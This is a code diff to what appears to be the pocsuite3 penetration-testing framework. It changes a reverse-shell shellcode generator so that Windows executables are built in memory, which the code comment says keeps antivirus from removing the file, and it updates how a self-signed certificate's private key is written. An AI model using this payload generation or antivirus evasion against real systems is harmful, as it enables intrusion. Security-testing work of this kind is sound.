@@ -109,7 +109,7 @@ def generate_shellcode_list(listener_ip, listener_port, os_target=OS.WINDOWS, os
     filepath = os.path.join(paths.POCSUITE_TMP_PATH, filename)
     if os_target == OS.WINDOWS:
         filepath = os.path.join(paths.POCSUITE_TMP_PATH, filename) + '.exe'
-    _ = s.create_shellcode(
+    shellcode = s.create_shellcode(
         connection_type,
         encode='',
         make_exe=1,
@@ -118,12 +118,18 @@ def generate_shellcode_list(listener_ip, listener_port, os_target=OS.WINDOWS, os
         filename=filename,
         # use_precompiled=False
     )
-    if not os.path.exists(filepath):
-        raise PocsuiteGenericException("generate file does not exist!")
-    with open(filepath, 'rb') as f:
-        data = f.read()
-
-    os.unlink(filepath)
+    if os_target == OS.WINDOWS:
+        # Build the exe in memory. Reading it back from disk fails when
+        # antivirus software blocks or removes the generated file.
+        from pocsuite3.shellcodes.generator import ShellcodeToExe
+        exe_gen = ShellcodeToExe(shellcode, os_target, os_target_arch, filename=filename)
+        data, _ = exe_gen.make_executable()
+    else:
+        if not os.path.exists(filepath):
+            raise PocsuiteGenericException("generate file does not exist!")
+        with open(filepath, 'rb') as f:
+            data = f.read()
+        os.unlink(filepath)
     if profix is None:
         if os_target == OS.WINDOWS:
             profix = "cmd.exe /q /c "
@@ -216,7 +222,13 @@ def gen_cert(countryName='',
         logger.info("Successfully generated a self-signed certificate")
         with open(filepath, "wb+") as fw:
             fw.write(crypto.dump_certificate(crypto.FILETYPE_PEM, cert))
-            fw.write(crypto.dump_privatekey(crypto.FILETYPE_PEM, k))
+            from cryptography.hazmat.primitives import serialization
+            private_key = k.to_cryptography_key().private_bytes(
+                encoding=serialization.Encoding.PEM,
+                format=serialization.PrivateFormat.TraditionalOpenSSL,
+                encryption_algorithm=serialization.NoEncryption()
+            )
+            fw.write(private_key)
     except ImportError:
         logger.warning('pyOpenSSL not installed, use hard-code certificate instead')
         # base64 encoding to avoid cert leak warning
